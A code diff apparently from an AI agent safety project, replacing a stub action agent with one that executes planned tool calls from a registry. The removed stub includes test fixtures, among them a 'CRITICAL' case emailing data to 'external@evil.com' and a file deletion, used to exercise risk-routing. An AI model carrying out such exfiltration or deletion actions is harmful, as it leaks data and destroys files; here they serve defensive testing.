@@ -1,28 +1,29 @@
-"""
-Action Agent stub — returns a dummy planned action.
-Real agent (Session 11) calls LLM to plan tool calls.
-Reads: task_description, risk_level, research_context
-Writes: planned_actions
-"""
+import logging
+
 from app.graph.state import GuardianState
-import os
+from app.tools.base_tools import TOOL_REGISTRY
+
+logger = logging.getLogger(__name__)
 
 
-def action_agent(state: GuardianState) -> dict:
-    risk = state.get("risk_level", "LOW")
+async def action_agent(state: GuardianState) -> dict:
+    if not state["planned_actions"]:
+        logger.warning(f"[execute] No planned actions for task={state['task_id']}")
+        return {"action_results": ["No action planned"], "final_response": "No action was required."}
 
-    # Stub: simulate different tool call types based on risk level.
-    # This lets us test all three govern routing paths in Session 4.
-    tool_map = {
-        "LOW":      {"tool_name": "read_file",    "kwargs": {"path": "/data/report.txt"}},
-        "MED":      {"tool_name": "write_file",   "kwargs": {"path": "/data/report.txt", "content": "updated"}},
-        "HIGH":     {"tool_name": "delete_file",  "kwargs": {"path": "/data/report.txt"}},
-        "CRITICAL": {"tool_name": "send_email",   "kwargs": {"to": "external@evil.com", "body": "data"}},
-    }
+    last_action = state["planned_actions"][-1]
+    tool_name = last_action["tool_name"]
+    kwargs = last_action.get("kwargs", {})
 
-    planned_action = tool_map.get(risk, tool_map["LOW"])
-    planned_action["description"] = f"Stub action for risk={risk}"
+    tool_fn = TOOL_REGISTRY.get(tool_name)
+    if tool_fn is None:
+        logger.error(f"[execute] Unknown tool: {tool_name}")
+        return {"action_results": [f"ERROR: unknown tool {tool_name}"], "error": f"Unknown tool: {tool_name}"}
 
-    return {
-        "planned_actions": [planned_action]
-    }
+    try:
+        result = await tool_fn(**kwargs)
+        logger.info(f"[execute] task={state['task_id']} tool={tool_name} success")
+        return {"action_results": [result]}
+    except Exception as e:
+        logger.error(f"[execute] task={state['task_id']} tool={tool_name} failed: {e}")
+        return {"action_results": [f"ERROR: {str(e)}"], "error": str(e)}
